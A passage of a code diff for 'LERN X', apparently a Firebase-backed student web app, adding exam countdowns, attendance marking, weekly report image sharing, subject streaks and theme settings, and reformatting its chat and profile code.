+      const subs=Object.entries(SUBJECTS).map(([sid,s])=>({sid,...s}));
+      html+=`<div class="countdown-card" style="background:linear-gradient(135deg,#a06cff,#e8457c)"><h3>${esc(exam.name)}</h3><div class="big">${daysLeft}</div><div class="sub">days · ${subs.length} subjects to cover</div></div>`;
+      if(daysLeft>0&&subs.length){
+        const perSubject=Math.floor(daysLeft/subs.length);
+        html+=`<div style="padding:14px 16px;font-size:12px;color:var(--tx2);font-weight:700;text-transform:uppercase;letter-spacing:.5px;">Suggested Schedule</div>`;
+        subs.forEach(s=>{
+          html+=`<div class="period" style="border-left-color:${s.color||'#a06cff'}"><div class="time"><div class="t1">${perSubject}</div><div class="t2">days</div></div><div class="body"><h4>${esc(s.name)}</h4><p>Complete ${Object.keys(VIDEOS[s.sid]||{}).length} videos + formulas + 1 quiz</p></div></div>`;
+        });
+        html+=`<button class="btn1" style="margin:16px;" onclick="shareStudyPlan()"><i class="fas fa-share"></i> Share Plan</button>`;
+      }
+    }
   }
   b.innerHTML=html;
 }
+
 window.setStudyTab=function(t){studyTab=t;renderHome()};
 window.setDay=function(d){curDay=d;renderHome()};
+window.toggleAttendance=async function(pid){
+  const tk=todayKey();
+  const cur=(ATTENDANCE[tk]||{})[pid]?.status;
+  const next=cur==="present"?"absent":cur==="absent"?null:"present";
+  if(next){await set(ref(db,`attendance/${ME.uid}/${tk}/${pid}`),{status:next,ts:Date.now()});toast(next==="present"?"Marked present ✅":"Marked absent")}
+  else{await remove(ref(db,`attendance/${ME.uid}/${tk}/${pid}`));toast("Cleared")}
+};
+
+window.shareStudyPlan=async function(){
+  toast("Generating image...",2000);
+  // Just share via Web Share API with text
+  if(navigator.share){try{await navigator.share({title:"My Study Plan",text:"Check my LERN X study plan!"})}catch(e){}}
+  else toast("Plan generated");
+};
 
 window.newDailyGoal=async function(){
   const r=await SW.fire({title:"Add Today's Goal",html:`<input id="gText" class="swal2-input" placeholder="Goal description"><input id="gNote" class="swal2-input" placeholder="Note (optional)" style="margin-top:8px">`,showCancelButton:true,confirmButtonText:"Add",preConfirm:()=>{const t=document.getElementById("gText").value.trim();if(!t){Swal.showValidationMessage("Enter goal");return false}return{text:t,note:document.getElementById("gNote").value.trim()}}});
-  if(!r.value)return;const gRef=push(ref(db,`dailygoals/${ME.uid}/${todayKey()}`));
-  await set(gRef,{text:r.value.text,note:r.value.note,done:false,ts:Date.now()});toast("Goal added ✅");
+  if(!r.value)return;const gRef=push(ref(db,`dailygoals/${ME.uid}/${todayKey()}`));await set(gRef,{text:r.value.text,note:r.value.note,done:false,ts:Date.now()});toast("Goal added ✅");
 };
 window.toggleGoal=async function(gid){const tk=todayKey();const g=(DAILY_GOALS[tk]||{})[gid];if(!g)return;await update(ref(db,`dailygoals/${ME.uid}/${tk}/${gid}`),{done:!g.done});setTimeout(checkAchievements,500)};
 window.delGoal=async function(gid){await remove(ref(db,`dailygoals/${ME.uid}/${todayKey()}/${gid}`));toast("Deleted")};
@@ -754,6 +1095,7 @@ window.startFocus=function(min){
 window.stopFocus=function(){if(timerState.int)clearInterval(timerState.int);timerState.running=false;renderHome()};
 async function saveStudySession(min,subject){const sRef=push(ref(db,`studysessions/${ME.uid}`));await set(sRef,{min,subject:subject||null,ts:Date.now()});setTimeout(checkAchievements,500)}
 
+/* ═══ STATS TAB ═══ */
 function renderStats(){
   const b=$("homeBody");const ts=todayStats();
   const watched=Object.keys(PROGRESS.watched||{}).length;
@@ -764,25 +1106,77 @@ function renderStats(){
   const days=new Set(watchedTs.map(ts=>new Date(ts).toDateString()));
   let streak=0;const today=new Date();for(let i=0;i<30;i++){const d=new Date(today);d.setDate(d.getDate()-i);if(days.has(d.toDateString()))streak++;else if(i>0)break}
   let html=`<div style="padding:14px 16px 6px"><h2 style="font-size:22px;font-weight:800;">Your Progress</h2><p style="color:var(--tx2);font-size:13px;margin-top:4px;">Keep going — you're doing great!</p></div>`;
-  html+=`<div class="stats-grid"><div class="stat-card"><div class="ic" style="background:linear-gradient(135deg,#a06cff,#e8457c)"><i class="fas fa-play"></i></div><b>${watched}</b><small>Videos Watched</small></div><div class="stat-card"><div class="ic" style="background:linear-gradient(135deg,#4ae3d0,#5eb8ff)"><i class="fas fa-clock"></i></div><b>${Math.floor(totalMin/60)}h ${totalMin%60}m</b><small>Study Time</small></div><div class="stat-card"><div class="ic" style="background:linear-gradient(135deg,#f0b232,#f15c6d)"><i class="fas fa-bullseye"></i></div><b>${goalsDone}</b><small>Goals Done</small></div><div class="stat-card"><div class="ic" style="background:linear-gradient(135deg,#22c55e,#4ae3d0)"><i class="fas fa-fire"></i></div><b>${streak}🔥</b><small>Day Streak</small></div></div>`;
+  html+=`<div class="stats-grid"><div class="stat-card"><div class="ic" style="background:linear-gradient(135deg,#a06cff,#e8457c)"><i class="fas fa-play"></i></div><b>${watched}</b><small>Videos</small></div><div class="stat-card"><div class="ic" style="background:linear-gradient(135deg,#4ae3d0,#5eb8ff)"><i class="fas fa-clock"></i></div><b>${Math.floor(totalMin/60)}h ${totalMin%60}m</b><small>Study</small></div><div class="stat-card"><div class="ic" style="background:linear-gradient(135deg,#f0b232,#f15c6d)"><i class="fas fa-bullseye"></i></div><b>${goalsDone}</b><small>Goals</small></div><div class="stat-card"><div class="ic" style="background:linear-gradient(135deg,#22c55e,#4ae3d0)"><i class="fas fa-fire"></i></div><b>${streak}🔥</b><small>Streak</small></div></div>`;
+  
+  // Weekly report card
+  html+=`<div style="padding:14px 16px 6px;display:flex;justify-content:space-between;align-items:center;"><h3 style="font-size:14px;font-weight:800;color:var(--gr2);text-transform:uppercase;letter-spacing:.5px;">This Week</h3><button class="btn-mini btn-gr" onclick="showWeeklyReport()"><i class="fas fa-share"></i> Share</button></div>`;
   html+=`<div class="today-card"><h3><i class="fas fa-calendar-day"></i> Today</h3><div class="today-stats"><div class="today-stat"><b>${ts.watched}</b><small>Watched</small></div><div class="today-stat"><b>${ts.studyMin}</b><small>Min</small></div><div class="today-stat"><b>${ts.goalsDone}/${ts.goalsTotal}</b><small>Goals</small></div></div></div>`;
+  
+  // Subject streaks
+  const subjStreaks=Object.keys(SUBJECTS).map(sid=>({sid,name:SUBJECTS[sid].name,streak:calcSubjectStreak(sid),color:SUBJECTS[sid].color})).filter(s=>s.streak>0).sort((a,b)=>b.streak-a.streak);
+  if(subjStreaks.length){
+    html+=`<div style="padding:14px 16px 4px;font-size:12px;font-weight:800;color:var(--gr2);text-transform:uppercase;letter-spacing:.5px;">Subject Streaks</div>`;
+    html+=`<div style="padding:0 14px 8px;">${subjStreaks.map(s=>`<div style="display:flex;align-items:center;gap:10px;padding:8px 12px;background:var(--bg3);border-radius:12px;margin-bottom:6px;"><div style="width:36px;height:36px;border-radius:10px;background:${s.color||'linear-gradient(135deg,#a06cff,#e8457c)'};display:flex;align-items:center;justify-content:center;color:#fff;font-size:14px;"><i class="fas fa-fire"></i></div><div style="flex:1;font-size:13px;font-weight:600;">${esc(s.name)}</div><div class="streak-badge">🔥 ${s.streak}d</div></div>`).join("")}</div>`;
+  }
+  
   const dayLabels=["S","M","T","W","T","F","S"];const todayIdx=new Date().getDay();
-  html+=`<div style="padding:14px 16px 4px;font-size:12px;font-weight:800;color:var(--gr2);text-transform:uppercase;letter-spacing:.5px;">This week</div><div style="display:flex;gap:6px;margin:8px 14px;padding:14px;background:var(--bg3);border-radius:16px;justify-content:space-between;">${dayLabels.map((d,i)=>{const day=new Date();day.setDate(day.getDate()-(todayIdx-i));const act=days.has(day.toDateString());return`<div style="flex:1;text-align:center;"><div style="width:100%;aspect-ratio:1;border-radius:10px;background:${act?'linear-gradient(135deg,#a06cff,#e8457c)':'rgba(255,255,255,.06)'};display:flex;align-items:center;justify-content:center;color:${act?'#fff':'var(--tx3)'};font-size:11px;font-weight:800;">${act?'<i class="fas fa-check"></i>':d}</div><div style="font-size:10px;color:var(--tx3);margin-top:4px;font-weight:700;">${d}</div></div>`}).join("")}</div>`;
+  html+=`<div style="padding:14px 16px 4px;font-size:12px;font-weight:800;color:var(--gr2);text-transform:uppercase;letter-spacing:.5px;">Weekly Activity</div><div style="display:flex;gap:6px;margin:8px 14px;padding:14px;background:var(--bg3);border-radius:16px;justify-content:space-between;">${dayLabels.map((d,i)=>{const day=new Date();day.setDate(day.getDate()-(todayIdx-i));const act=days.has(day.toDateString());return`<div style="flex:1;text-align:center;"><div style="width:100%;aspect-ratio:1;border-radius:10px;background:${act?'linear-gradient(135deg,#a06cff,#e8457c)':'rgba(255,255,255,.06)'};display:flex;align-items:center;justify-content:center;color:${act?'#fff':'var(--tx3)'};font-size:11px;font-weight:800;">${act?'<i class="fas fa-check"></i>':d}</div><div style="font-size:10px;color:var(--tx3);margin-top:4px;font-weight:700;">${d}</div></div>`}).join("")}</div>`;
+  
   html+=`<div style="padding:18px 16px 0;font-size:12px;font-weight:800;color:var(--gr2);text-transform:uppercase;letter-spacing:.5px;">Achievements</div>`;
   ACHIEVEMENTS.forEach(a=>{const unlocked=(PROGRESS.achievements||{})[a.id]||false;html+=`<div class="achievement ${unlocked?'':'locked'}"><div class="aic" style="background:${a.color}"><i class="fas ${a.icon}"></i></div><div><b>${a.name}</b><small>${a.desc}</small></div>${unlocked?'<i class="fas fa-check-circle" style="color:var(--gn);margin-left:auto;"></i>':''}</div>`});
   b.innerHTML=html;setTimeout(checkAchievements,500);
 }
 
+window.showWeeklyReport=async function(){
+  toast("Generating...",2000);
+  const weekAgo=Date.now()-7*86400000;
+  const watchedWeek=Object.values(PROGRESS.watched||{}).filter(ts=>ts>weekAgo).length;
+  const studyWeek=Object.values(STUDY_SESSIONS||{}).filter(s=>s.ts>weekAgo).reduce((a,s)=>a+(s.min||0),0);
+  const goalsWeek=Object.values(DAILY_GOALS||{}).reduce((acc,day)=>{Object.values(day).forEach(g=>{if(g.done&&g.ts>weekAgo)acc++});return acc},0);
+  const daysActive=new Set(Object.values(PROGRESS.watched||{}).filter(ts=>ts>weekAgo).map(ts=>new Date(ts).toDateString())).size;
+  
+  const html=`<h3><i class="fas fa-calendar-week" style="margin-right:8px;"></i>Weekly Report</h3>
+    <div id="reportCard" class="report-card">
+      <h3>📊 Weekly Report</h3>
+      <div class="sub">${new Date(weekAgo).toLocaleDateString()} - ${new Date().toLocaleDateString()}</div>
+      <div class="row"><div class="cell"><b>${studyWeek}</b><small>Min Studied</small></div><div class="cell"><b>${watchedWeek}</b><small>Videos</small></div></div>
+      <div class="row"><div class="cell"><b>${goalsWeek}</b><small>Goals Done</small></div><div class="cell"><b>${daysActive}/7</b><small>Active Days</small></div></div>
+      <div style="text-align:center;font-size:11px;opacity:.7;margin-top:8px;">LERN X · Keep going! 💪</div>
+    </div>
+    <div style="display:flex;gap:8px;margin-top:12px;">
+      <button class="btn1" onclick="shareReportAsImage()"><i class="fas fa-download"></i> Download</button>
+      <button class="btn1" style="background:var(--bg4)" onclick="closeSheet()">Close</button>
+    </div>`;
+  openSheet(html);
+};
+
+window.shareReportAsImage=async function(){
+  const el=$("reportCard");if(!el)return;
+  try{
+    toast("Generating image...",3000);
+    const canvas=await html2canvas(el,{scale:2,backgroundColor:null});
+    const blob=await new Promise(r=>canvas.toBlob(r,"image/png"));
+    if(navigator.share&&navigator.canShare){
+      const file=new File([blob],"lernx-weekly.png",{type:"image/png"});
+      if(navigator.canShare({files:[file]})){await navigator.share({files:[file],title:"Weekly Report"});return}
+    }
+    const url=URL.createObjectURL(blob);
+    const a=document.createElement("a");a.href=url;a.download="lernx-weekly.png";a.click();
+    toast("Downloaded ✅");
+  }catch(e){toast("Failed: "+e.message)}
+};
+
+/* ═══ ME TAB ═══ */
 function renderMe(){
   const b=$("homeBody");
-  let html=`<div style="padding:30px 20px 20px;text-align:center;background:linear-gradient(180deg,#3a1d5c,#151d3e);border-radius:0 0 30px 30px;"><div class="av ${ME.online?'on':''}" style="width:110px;height:110px;font-size:40px;margin:0 auto;cursor:pointer;" onclick="document.getElementById('meAvFile').click()">${ME.photoURL?`<img src="${ME.photoURL}">`:ini(ME.name)}<span class="dot"></span></div><input type="file" id="meAvFile" accept="image/*" hidden onchange="pickMeAv(this)"><h2 style="font-size:22px;font-weight:800;margin-top:14px;display:flex;align-items:center;justify-content:center;gap:6px;">${esc(ME.name||"User")}${meIsAdmin()?'<i class="fas fa-shield-halved" style="color:var(--am);font-size:14px;"></i>':''}</h2><p style="font-size:13px;color:var(--tx2);margin-top:4px;">${esc(ME.phone||'')}</p><p style="font-size:13px;color:var(--tx2);margin-top:8px;max-width:280px;margin-left:auto;margin-right:auto;">${esc(ME.about||'')}</p><div style="margin-top:10px;display:flex;justify-content:center;gap:6px;flex-wrap:wrap;"><span class="tag ${ME.online?'gn':'rd'}">${ME.online?'🟢 Online':'⚫ Offline'}</span>${meIsAdmin()?'<span class="tag am"><i class="fas fa-shield-halved"></i> Admin</span>':''}</div></div>`;
+  let html=`<div style="padding:30px 20px 20px;text-align:center;background:linear-gradient(180deg,#3a1d5c,#151d3e);border-radius:0 0 30px 30px;"><div class="av ${ME.online?'on':''}" style="width:110px;height:110px;font-size:40px;margin:0 auto;cursor:pointer;" onclick="document.getElementById('meAvFile').click()">${ME.photoURL?`<img src="${ME.photoURL}">`:ini(ME.name)}<span class="dot"></span></div><input type="file" id="meAvFile" accept="image/*" hidden onchange="pickMeAv(this)"><h2 style="font-size:22px;font-weight:800;margin-top:14px;color:#eef2ff;display:flex;align-items:center;justify-content:center;gap:6px;">${esc(ME.name||"User")}${meIsAdmin()?'<i class="fas fa-shield-halved" style="color:#f0b232;font-size:14px;"></i>':''}</h2><p style="font-size:13px;color:#a8b3d6;margin-top:4px;">${esc(ME.phone||'')}</p><p style="font-size:13px;color:#a8b3d6;margin-top:8px;max-width:280px;margin-left:auto;margin-right:auto;">${esc(ME.about||'')}</p><div style="margin-top:10px;display:flex;justify-content:center;gap:6px;flex-wrap:wrap;"><span class="tag ${ME.online?'gn':'rd'}">${ME.online?'🟢 Online':'⚫ Offline'}</span>${meIsAdmin()?'<span class="tag am"><i class="fas fa-shield-halved"></i> Admin</span>':''}</div></div>`;
   html+=`<div class="sheet-item" onclick="editProfile()"><i class="fas fa-pen"></i><div class="lbl"><b>Edit Profile</b><small>Name, about, photo</small></div><i class="fas fa-chevron-right" style="color:var(--tx3);font-size:12px;margin-left:auto;"></i></div>`;
-  html+=`<div class="sheet-item" onclick="openMySessions()"><i class="fas fa-clock"></i><div class="lbl"><b>My Activity</b><small>Session history & time</small></div><i class="fas fa-chevron-right" style="color:var(--tx3);font-size:12px;margin-left:auto;"></i></div>`;
+  html+=`<div class="sheet-item" onclick="openMySessions()"><i class="fas fa-clock"></i><div class="lbl"><b>My Activity</b><small>Session history</small></div><i class="fas fa-chevron-right" style="color:var(--tx3);font-size:12px;margin-left:auto;"></i></div>`;
   html+=`<div class="sheet-item" onclick="showPermsScreen()"><i class="fas fa-shield-halved"></i><div class="lbl"><b>Permissions</b><small>Manage app permissions</small></div><i class="fas fa-chevron-right" style="color:var(--tx3);font-size:12px;margin-left:auto;"></i></div>`;
   if(meIsAdmin())html+=`<div class="sheet-item" onclick="openAdmin()"><i class="fas fa-shield-halved" style="color:var(--vi);"></i><div class="lbl"><b>Admin Panel</b><small>Manage app</small></div><i class="fas fa-chevron-right" style="color:var(--tx3);font-size:12px;margin-left:auto;"></i></div>`;
   html+=`<div class="sheet-item" onclick="openSettings()"><i class="fas fa-gear"></i><div class="lbl"><b>Settings</b></div><i class="fas fa-chevron-right" style="color:var(--tx3);font-size:12px;margin-left:auto;"></i></div>`;
   html+=`<div class="sheet-item" onclick="logoutUser()"><i class="fas fa-right-from-bracket" style="color:var(--rd);"></i><div class="lbl"><b style="color:var(--rd);">Logout</b></div></div>`;
-  html+=`<div style="text-align:center;padding:24px;color:var(--tx3);font-size:11px;">LERN X · v2.4 · by zero dev</div>`;
+  html+=`<div style="text-align:center;padding:24px;color:var(--tx3);font-size:11px;">LERN X · v3.0 · by zero dev</div>`;
   b.innerHTML=html;
 }
 window.pickMeAv=async function(inp){const f=inp.files[0];if(!f)return;if(f.size>5*1024*1024){toast("Max 5MB");return}toast("Uploading...",3000);try{const b=await compressImg(f,512,0.85);const u=await upImgBlob(b,"av.jpg");await update(ref(db,"users/"+ME.uid),{photoURL:u});toast("Updated ✅")}catch(e){toast("Failed: "+e.message)}};
@@ -790,19 +1184,25 @@ window.editProfile=async function(){
   const r=await SW.fire({title:"Edit Profile",html:`<input id="epName" class="swal2-input" placeholder="Name" value="${esc(ME.name||'')}"><input id="epAbout" class="swal2-input" placeholder="About" value="${esc(ME.about||'')}" style="margin-top:8px">`,showCancelButton:true,confirmButtonText:"Save",preConfirm:()=>{const n=document.getElementById("epName").value.trim();if(!n){Swal.showValidationMessage("Name required");return false}return{name:n,about:document.getElementById("epAbout").value.trim()}}});
   if(r.value){await update(ref(db,"users/"+ME.uid),r.value);toast("Saved ✅")}
 };
-window.openMySessions=async function(){
-  toast("Loading...",1500);const snap=await get(ref(db,"sessions/"+ME.uid));const all=snap.val()||{};
-  const list=Object.entries(all).map(([id,s])=>({id,...s})).sort((a,b)=>(b.start||0)-(a.start||0)).slice(0,30);
-  openSheet(`<h3><i class="fas fa-clock" style="margin-right:8px;color:var(--cy);"></i>My Sessions</h3><p style="font-size:12px;color:var(--tx2);margin-bottom:14px;">Last 30 sessions</p>${list.length?list.map(s=>{const startT=new Date(s.start).toLocaleString([],{hour:'2-digit',minute:'2-digit',day:'2-digit',month:'short'});const endT=s.end?new Date(s.end).toLocaleTimeString([],{hour:'2-digit',minute:'2-digit'}):'still online';return`<div style="padding:12px;background:var(--bg3);border-radius:12px;margin-bottom:8px;display:flex;gap:10px;align-items:center;"><div style="width:44px;height:44px;border-radius:12px;background:${s.end?'rgba(94,184,255,.2)':'rgba(34,197,94,.2)'};display:flex;align-items:center;justify-content:center;color:${s.end?'var(--bl)':'var(--gn)'};font-size:16px;"><i class="fas fa-${s.end?'sign-out-alt':'signal'}"></i></div><div style="flex:1;"><b style="font-size:13px;display:block;">${startT} → ${endT}</b><small style="font-size:11.5px;color:var(--tx2);">${s.duration||0} minutes</small></div></div>`}).join(""):`<div class="empty" style="padding:30px 20px;"><i class="fas fa-clock"></i><p>No sessions yet</p></div>`}`);
+window.openMySessions=async function(){toast("Loading...",1500);const snap=await get(ref(db,"sessions/"+ME.uid));const all=snap.val()||{};const list=Object.entries(all).map(([id,s])=>({id,...s})).sort((a,b)=>(b.start||0)-(a.start||0)).slice(0,30);openSheet(`<h3><i class="fas fa-clock" style="margin-right:8px;color:var(--cy);"></i>My Sessions</h3><p style="font-size:12px;color:var(--tx2);margin-bottom:14px;">Last 30 sessions</p>${list.length?list.map(s=>{const startT=new Date(s.start).toLocaleString([],{hour:'2-digit',minute:'2-digit',day:'2-digit',month:'short'});const endT=s.end?new Date(s.end).toLocaleTimeString([],{hour:'2-digit',minute:'2-digit'}):'online';return`<div style="padding:12px;background:var(--bg3);border-radius:12px;margin-bottom:8px;display:flex;gap:10px;align-items:center;"><div style="width:44px;height:44px;border-radius:12px;background:${s.end?'rgba(94,184,255,.2)':'rgba(34,197,94,.2)'};display:flex;align-items:center;justify-content:center;color:${s.end?'var(--bl)':'var(--gn)'};font-size:16px;"><i class="fas fa-${s.end?'sign-out-alt':'signal'}"></i></div><div style="flex:1;"><b style="font-size:13px;display:block;">${startT} → ${endT}</b><small style="font-size:11.5px;color:var(--tx2);">${s.duration||0} min</small></div></div>`}).join(""):`<div class="empty" style="padding:30px 20px;"><i class="fas fa-clock"></i><p>No sessions yet</p></div>`}`)};
+
+window.openSettings=function(){
+  const cur=getTheme();
+  openSheet(`<h3><i class="fas fa-gear" style="margin-right:8px;"></i>Settings</h3>
+    <div style="padding:8px 10px;font-size:12px;font-weight:700;color:var(--tx3);text-transform:uppercase;">Theme</div>
+    <div style="display:flex;gap:8px;padding:0 10px 12px;">
+      ${[["dark","Dark","fa-moon"],["light","Light","fa-sun"],["amoled","AMOLED","fa-circle"]].map(([t,n,ic])=>`<button class="chip ${cur===t?'on':''}" onclick="applyTheme('${t}');closeSheet();openSettings();" style="flex:1"><i class="fas ${ic}"></i> ${n}</button>`).join("")}
+    </div>
+    <div class="sheet-item" onclick="toggleFullscreen()"><i class="fas fa-expand"></i><div class="lbl"><b>Fullscreen</b></div></div>
+    <div class="sheet-item" onclick="clearLocalCache()"><i class="fas fa-trash"></i><div class="lbl"><b>Clear Local Cache</b><small>Reset local data</small></div></div>
+  `);
 };
-window.openSettings=function(){openSheet(`<h3><i class="fas fa-gear" style="margin-right:8px;"></i>Settings</h3><div class="sheet-item" onclick="toggleFullscreen()"><i class="fas fa-expand"></i><div class="lbl"><b>Fullscreen</b></div></div><div class="sheet-item" onclick="clearLocalCache()"><i class="fas fa-trash"></i><div class="lbl"><b>Clear Local Cache</b><small>Reset local data</small></div></div>`)};
 window.clearLocalCache=async function(){const r=await SW.fire({icon:"warning",title:"Clear cache?",text:"You'll be logged out.",showCancelButton:true,confirmButtonText:"Clear"});if(r.isConfirmed){cache.clear();setTimeout(()=>location.reload(),500)}};
 window.logoutUser=async function(){const r=await SW.fire({icon:"question",title:"Logout?",showCancelButton:true,confirmButtonText:"Logout"});if(!r.isConfirmed)return;try{await update(ref(db,"users/"+ME.uid),{online:false})}catch(e){}endSession();cache.clear();try{await signOut(auth)}catch(e){}location.reload()};
 window.toggleFullscreen=function(){if(!document.fullscreenElement){document.documentElement.requestFullscreen?.().catch(()=>toast("Fullscreen not supported"))}else{document.exitFullscreen?.()}};
-window.openMenu=function(){
-  openSheet(`<h3><i class="fas fa-bars" style="margin-right:8px;"></i>Menu</h3><div class="sheet-item" onclick="closeSheet();setTab('me')"><i class="fas fa-user"></i><div class="lbl"><b>My Profile</b></div></div><div class="sheet-item" onclick="closeSheet();showPermsScreen()"><i class="fas fa-shield-halved"></i><div class="lbl"><b>Permissions</b></div></div>${meIsAdmin()?`<div class="sheet-item" onclick="closeSheet();openAdmin()"><i class="fas fa-shield-halved"></i><div class="lbl"><b>Admin Panel</b></div></div>`:''}<div class="sheet-item" onclick="closeSheet();logoutUser()"><i class="fas fa-right-from-bracket" style="color:var(--rd);"></i><div class="lbl"><b style="color:var(--rd);">Logout</b></div></div>`);
-};
+window.openMenu=function(){openSheet(`<h3><i class="fas fa-bars" style="margin-right:8px;"></i>Menu</h3><div class="sheet-item" onclick="closeSheet();setTab('me')"><i class="fas fa-user"></i><div class="lbl"><b>My Profile</b></div></div><div class="sheet-item" onclick="closeSheet();showPermsScreen()"><i class="fas fa-shield-halved"></i><div class="lbl"><b>Permissions</b></div></div>${meIsAdmin()?`<div class="sheet-item" onclick="closeSheet();openAdmin()"><i class="fas fa-shield-halved"></i><div class="lbl"><b>Admin Panel</b></div></div>`:''}<div class="sheet-item" onclick="closeSheet();logoutUser()"><i class="fas fa-right-from-bracket" style="color:var(--rd);"></i><div class="lbl"><b style="color:var(--rd);">Logout</b></div></div>`)};
 
+/* ═══ CHAT ═══ */
 function dispName(u){return(u&&((u.uid&&SAVED[u.uid]&&SAVED[u.uid].name)||u.name))||"User"}
 function nameH(u){const b=(isAdmin(u)||u.verified)?'<i class="fas fa-check-circle" style="color:var(--am);font-size:12px;"></i>':"";return`${esc(dispName(u))} ${b}`}
 function avH(u){const p=u.photoURL?`<img src="${u.photoURL}">`:ini(u.name);const on=u.online?"on":"";return`<div class="av ${on}">${p}<span class="dot"></span></div>`}
@@ -814,6 +1214,7 @@ function renderChats(){
   if(!list.length){b.innerHTML=`<div class="empty"><i class="fas fa-comments"></i><h3>No chats yet</h3><p>Tap search button to find users</p><button class="btn1" style="max-width:240px;margin-top:8px;" onclick="openGlobalSearch()"><i class="fas fa-search"></i> Search Users</button></div>`;return}
   b.innerHTML=list.map(({cid,chat,otherId,other})=>{const unread=unreadLocal[cid]||0;return`<div class="ci" onclick="openChat('${otherId}')">${avH(other)}<div class="ci-info"><div class="ci-top"><div class="ci-name">${nameH(other)}</div><div class="ci-time">${fmtT(chat.lastTime)}</div></div><div class="ci-bot"><div class="ci-msg">${esc(chat.lastMessage||"")}</div>${unread?`<div class="ci-un">${unread}</div>`:""}</div></div></div>`}).join("");
 }
+
 window.openChat=async function(uid){
   curChatId=[ME.uid,uid].sort().join("__");
   const s=await get(ref(db,"chats/"+curChatId));let c=s.val();
@@ -825,11 +1226,12 @@ window.openChat=async function(uid){
   setTimeout(()=>$("msgIn").focus(),100);loadMessages();watchTyping();
 };
 window.closeChat=function(){if(msgUn){off(ref(db,"messages/"+curChatId));msgUn=null}if(typUn){off(ref(db,"typing/"+curChatId));typUn=null}remove(ref(db,"typing/"+curChatId+"/"+ME.uid)).catch(()=>{});curChatId=null;curChat=null;curOther=null;show("home");renderHome()};
+
 function loadMessages(){
   const c=$("msgs");c.innerHTML='<div class="sp"></div>';
   msgUn=onValue(ref(db,"messages/"+curChatId),s=>{
     const d=s.val()||{};
-    const list=Object.entries(d).map(([k,v])=>({id:k,...v})).filter(m=>{if(m.deletedFor&&m.deletedFor[ME.uid])return false;return true}).sort((a,b)=>(a.ts||0)-(b.ts||0));
+    const list=Object.entries(d).map(([k,v])=>({id:k,...v})).filter(m=>!(m.deletedFor&&m.deletedFor[ME.uid])).sort((a,b)=>(a.ts||0)-(b.ts||0));
     list.forEach(m=>{if(m.sender!==ME.uid&&m.status!=="read"){update(ref(db,`messages/${curChatId}/${m.id}`),{status:"read"}).catch(()=>{})}});
     if(!list.length){c.innerHTML=`<div class="empty" style="padding:40px 20px;"><i class="fas fa-comment"></i><p>No messages yet. Say hi! 👋</p></div>`;return}
     list.forEach(m=>{MSGS[m.id]=m});
@@ -851,6 +1253,7 @@ function renderMsg(m){
 window.grow=function(el){el.style.height="auto";el.style.height=Math.min(el.scrollHeight,100)+"px"};
 window.msgKey=function(e){if(e.key==="Enter"&&!e.shiftKey){e.preventDefault();sendMsg()}};
 window.updateSendBtn=function(){const h=($("msgIn").value||"").trim().length>0;$("sendBtn").style.display=h?"flex":"none"};
+
 window.sendMsg=async function(){
   const inp=$("msgIn");const text=(inp.value||"").trim();
   if(!text||!curChatId)return;
@@ -858,457 +1261,340 @@ window.sendMsg=async function(){
   const yid=ytId(text);const payload={sender:ME.uid,text,type:yid?"video":"text",ts:Date.now(),status:"sent"};
   if(yid){payload.ytId=yid;payload.url=text}
   const mRef=push(ref(db,"messages/"+curChatId));
-  try{await set(mRef,payload);await update(ref(db,"chats/"+curChatId),{lastMessage:yid?"🎬 YouTube":text,lastTime:payload.ts,lastSender:ME.uid,participants:{...curChat.participants,[ME.uid]:true}});setTimeout(()=>update(mRef,{status:"delivered"}).catch(()=>{}),700);remove(ref(db,"typing/"+curChatId+"/"+ME.uid)).catch(()=>{})}catch(e){toast("Send failed")}
+  try{
+    await set(mRef,payload);
+    await update(ref(db,"chats/"+curChatId),{lastMessage:yid?"🎬 YouTube":text,lastTime:payload.ts,lastSender:ME.uid,participants:{...curChat.participants,[ME.uid]:true}});
+    setTimeout(()=>update(mRef,{status:"delivered"}).catch(()=>{}),700);
+    remove(ref(db,"typing/"+curChatId+"/"+ME.uid)).catch(()=>{});
+  }catch(e){toast("Send failed: "+e.message)}
 };
-window.sendImg=async function(inp){const f=inp.files[0];if(!f)return;inp.value="";toast("Sending...",1500);try{const b=await compressImg(f,1280,0.75);const u=await upImgBlob(b,"chat.jpg");const mRef=push(ref(db,"messages/"+curChatId));await set(mRef,{sender:ME.uid,type:"image",mediaUrl:u,text:"",ts:Date.now(),status:"sent"});await update(ref(db,"chats/"+curChatId),{lastMessage:"📷 Photo",lastTime:Date.now(),lastSender:ME.uid,participants:{...curChat.participants,[ME.uid]:true}})}catch(e){toast("Upload failed: "+e.message)}};
-window.openViewer=function(url){$("viewerContent").innerHTML=`<img src="${url}"><button class="vc" onclick="closeViewer()">Close</button>`;$("viewer").classList.add("on")};
-window.closeViewer=function(){$("viewer").classList.remove("on")};
-window.playChatVideo=function(yid){openSheet(`<h3><i class="fab fa-youtube" style="color:#ff0000;margin-right:8px"></i>Video</h3><div style="width:100%;aspect-ratio:16/9;border-radius:14px;overflow:hidden;background:#000;"><iframe src="https://www.youtube.com/embed/${yid}?autoplay=1&rel=0" style="width:100%;height:100%;border:none;" allow="autoplay; encrypted-media" allowfullscreen></iframe></div>`)};
-window.sig=function(){if(!curChatId)return;clearTimeout(typingT);const r=ref(db,"typing/"+curChatId+"/"+ME.uid);set(r,{at:Date.now()});typingT=setTimeout(()=>remove(r).catch(()=>{}),3000)};
-function watchTyping(){typUn=onValue(ref(db,"typing/"+curChatId),s=>{const d=s.val()||{};const any=Object.entries(d).some(([k,v])=>k!==ME.uid&&v&&Date.now()-(v.at||0)<5000);if(any){$("chStat").textContent="typing...";$("chStat").classList.add("ty")}else{$("chStat").textContent=stText(curOther);$("chStat").classList.remove("ty")}})}
-window.msgMenu=function(ev,mid){ev.preventDefault();openSheet(`<div class="sheet-item" onclick="copyMsg('${mid}');closeSheet()"><i class="fas fa-copy"></i><div class="lbl"><b>Copy</b></div></div><div class="sheet-item" onclick="delMe('${mid}');closeSheet()"><i class="fas fa-trash"></i><div class="lbl"><b>Delete for me</b></div></div>${MSGS[mid]?.sender===ME.uid?`<div class="sheet-item" onclick="delAll('${mid}');closeSheet()"><i class="fas fa-trash" style="color:var(--rd);"></i><div class="lbl"><b style="color:var(--rd);">Delete for everyone</b></div></div>`:''}`)};
-window.copyMsg=async function(mid){const s=await get(ref(db,`messages/${curChatId}/${mid}`));const m=s.val();if(!m?.text)return;try{await navigator.clipboard.writeText(m.text);toast("Copied")}catch(e){}};
-window.delMe=async function(mid){set(ref(db,`messages/${curChatId}/${mid}/deletedFor/${ME.uid}`),true);toast("Deleted")};
